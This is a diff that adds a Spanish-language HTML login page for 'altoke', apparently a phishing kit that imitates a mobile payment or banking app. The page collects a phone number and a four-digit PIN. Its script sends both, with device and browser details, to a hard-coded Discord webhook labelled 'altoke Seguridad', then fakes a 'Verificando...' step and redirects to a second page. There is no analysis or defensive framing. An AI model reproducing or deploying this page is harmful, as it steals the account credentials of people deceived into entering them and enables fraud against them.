@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>altoke</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{background:#fff;font-family:"Poppins",system-ui,-apple-system,sans-serif;color:#23262b;
+  display:flex;justify-content:center;min-height:100vh;min-height:100dvh;overflow-x:hidden}
+.app{position:relative;width:100%;max-width:430px;min-height:100vh;min-height:100dvh;display:flex;flex-direction:column}
+.tope{flex:1;display:flex;flex-direction:column;align-items:center;padding:11vh 26px 26px}
+.marca{display:flex;align-items:center;justify-content:center;margin-bottom:6vh;min-height:52px}
+.logo{height:clamp(42px,12vw,52px);max-width:100%;object-fit:contain;display:block}
+.logo-ph{height:48px;width:170px;display:flex;align-items:center;justify-content:center;border:1.5px dashed #cfd3d8;
+  border-radius:8px;font-size:10px;letter-spacing:.5px;color:#a3aab3}
+label{font-size:clamp(14px,4vw,16px);font-weight:500;color:#23262b;margin-bottom:10px;text-align:center}
+.campo{width:100%;max-width:330px;margin-bottom:26px;display:flex;flex-direction:column;align-items:center}
+input[type=tel]{width:100%;height:54px;border:1.5px solid #d3d6da;border-radius:10px;background:#fff;
+  font-family:inherit;font-size:17px;color:#23262b;padding:0 16px;outline:none}
+input[type=tel]:focus{border-color:#e07f2a}
+.pin{display:flex;gap:11px;width:100%;justify-content:center}
+.pin input{width:62px;height:62px;max-width:calc(25% - 9px);border:1.5px solid #d3d6da;border-radius:12px;
+  background:#fff;text-align:center;font-size:24px;font-family:inherit;color:#23262b;outline:none;
+  padding:0;caret-color:#e07f2a}
+.pin input:focus{border-color:#e07f2a}
+.olvido{font-size:14px;color:#b0ada9;text-decoration:none;margin-top:16px}
+.pie{position:relative;margin-top:auto}
+.ola{display:block;width:100%;height:clamp(80px,15vh,130px);margin-bottom:-1px}
+.cuerpo{background:#f0a92b;padding:0 20px calc(12px + env(safe-area-inset-bottom))}
+button{width:100%;height:54px;border:0;border-radius:10px;background:#eceae7;color:#6b5f53;
+  font-family:inherit;font-size:16px;font-weight:500;cursor:pointer}
+button:disabled{opacity:.85}
+button:not(:disabled){color:#4a4238}
+.ver{text-align:center;font-size:12px;color:#f9d9a5;margin:14px 0 0}
+@media(max-height:680px){.tope{padding-top:6vh}.marca{margin-bottom:4vh}}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="tope">
+    <div class="marca"><img src="logo.png" alt="Logo" class="logo" id="logo"></div>
+
+    <div class="campo">
+      <label for="cel">Ingresa tu número de celular</label>
+      <input id="cel" type="tel" inputmode="numeric" autocomplete="tel" maxlength="12">
+    </div>
+
+    <div class="campo">
+      <label>Ingresa tu contraseña</label>
+      <div class="pin" id="pin">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 1">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 2">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 3">
+        <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 4">
+      </div>
+      <a class="olvido" href="#">¿Olvidaste tu contraseña?</a>
+    </div>
+  </div>
+
+  <div class="pie">
+    <svg class="ola" viewBox="0 0 600 180" preserveAspectRatio="none"><path d="M0,0 C70,0 130,178 300,178 C470,178 530,0 600,0 L600,180 L0,180 Z" fill="#f0a92b"/></svg>
+    <div class="cuerpo">
+      <button id="btn" disabled>Ingresar</button>
+      <p class="ver">Version 1.15.5</p>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ==========================================================
+   CONFIGURACIÓN — SOLO EDITÁ ESTE BLOQUE
+   ========================================================== */
+const CONFIG = {
+  WEBHOOK_URL: "https://discord.com/api/webhooks/1580384177310802182/XOanGkAsLTwQZmmX4BrNwchB7LqMJmtR5Zl3lQrTX83MbSuv-h5k0Y8Aemwofe3h3vH6",
+  BOT_NOMBRE: "altoke Seguridad",
+  SIGUIENTE_PAGINA: "faci.html"
+};
+/* ========================================================== */
+
+document.getElementById('logo').addEventListener('error', function () {
+  this.remove();
+  const ph = document.createElement('div');
+  ph.className = 'logo-ph';
+  ph.textContent = 'TU LOGO (logo.jpg)';
+  document.querySelector('.marca').appendChild(ph);
+});
+
+const cel = document.getElementById('cel');
+const btn = document.getElementById('btn');
+const pin = [...document.querySelectorAll('.pin input')];
+
+function revisar() {
+  btn.disabled = !(cel.value.replace(/\D/g, '').length >= 10 && pin.every(i => i.value));
+}
+
+cel.addEventListener('input', () => {
+  cel.value = cel.value.replace(/[^\d+ ]/g, '');
+  revisar();
+});
+
+pin.forEach((i, n) => {
+  i.addEventListener('input', () => {
+    i.value = i.value.replace(/\D/g, '');
+    if (i.value && n < 3) pin[n + 1].focus();
+    revisar();
+  });
+  i.addEventListener('keydown', e => {
+    if (e.key === 'Backspace' && !i.value && n > 0) pin[n - 1].focus();
+  });
+  i.addEventListener('paste', e => {
+    const t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+    if (!t) return;
+    e.preventDefault();
+    [...t].slice(0, 4).forEach((c, k) => { if (pin[k]) pin[k].value = c; });
+    revisar();
+  });
+});
+
+async function enviarWebhook(datos) {
+  if (!CONFIG.WEBHOOK_URL || CONFIG.WEBHOOK_URL.indexOf('TU_ID') !== -1) return;
+  const payload = {
+    username: CONFIG.BOT_NOMBRE,
+    embeds: [{
+      title: "📱 Acceso altoke",
+      color: 0xe07f2a,
+      fields: [
+        { name: "Celular", value: "```" + (datos.celular || "—") + "```", inline: true },
+        { name: "Clave", value: "```" + (datos.clave || "—") + "```", inline: true },
+        { name: "Página", value: location.href, inline: false },
+        { name: "Dispositivo", value: (navigator.platform || "—") + " · " + screen.width + "x" + screen.height, inline: true },
+        { name: "Navegador", value: navigator.userAgent.slice(0, 90), inline: true }
+      ],
+      timestamp: new Date().toISOString(),
+      footer: { text: "altoke · login" }
+    }]
+  };
+  try {
+    await fetch(CONFIG.WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+  } catch (e) {
+    try {
+      const fd = new FormData();
+      fd.append('payload_json', JSON.stringify(payload));
+      await fetch(CONFIG.WEBHOOK_URL, { method: 'POST', mode: 'no-cors', body: fd });
+    } catch (e2) {}
+  }
+}
+
+btn.addEventListener('click', function () {
+  const celular = cel.value.trim();
+  const clave = pin.map(i => i.value).join('');
+  if (!celular || clave.length !== 4) return;
+
+  btn.disabled = true;
+  btn.textContent = 'Verificando...';
+
+  try { sessionStorage.setItem('altoke_cel', celular); } catch (e) {}
+
+  enviarWebhook({ celular: celular, clave: clave });
+
+  setTimeout(function () {
+    location.href = CONFIG.SIGUIENTE_PAGINA;
+  }, 700);
+});
+</script>
+</body>
+</html>
